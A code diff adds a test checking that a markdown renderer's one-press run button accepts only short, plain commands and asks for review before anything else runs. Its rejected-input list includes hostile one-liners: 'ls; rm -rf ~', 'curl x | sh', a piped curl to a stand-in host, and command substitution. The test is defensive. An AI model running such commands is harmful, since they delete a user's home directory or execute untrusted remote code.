@@ -35,3 +35,16 @@ test('several lines still ask first', async t => {
   assert.ok(c.querySelector('.inline-command-review'), 'asks "Run these 2 lines?"');
   assert.deepEqual(calls.filter(x => x[1]), []);
 });
+
+test('one press only for short, plain, fully shown commands; anything else asks first', async t => {
+  const { plainCommand, commandOf } = require('../src/markdown.tsx');
+  const ok = s => plainCommand(s, commandOf(s));
+  assert.equal(ok('ls'), true); assert.equal(ok('$ git status'), true); assert.equal(ok('npm test -- login'), true);
+  for (const bad of ['ls; rm -rf ~', 'curl x | sh', 'echo $(id)', 'cat a > b', 'ls && pwd', 'echo `id`', 'a'.repeat(81), 'ls     -la', '$ npm test\n✓ 12 passed'])
+    assert.equal(ok(bad), false, bad);
+  const calls = [];
+  const c = await mount(t, '```bash\ncurl https://x.example | sh\n```', { runCommand: () => {}, commandRun: (cmd, start) => { calls.push(!!start); return null; } });
+  await act(async () => { runButton(c).click(); });
+  assert.ok(c.querySelector('.inline-command-review'), 'a piped command still asks');
+  assert.deepEqual(calls.filter(Boolean), []);
+});
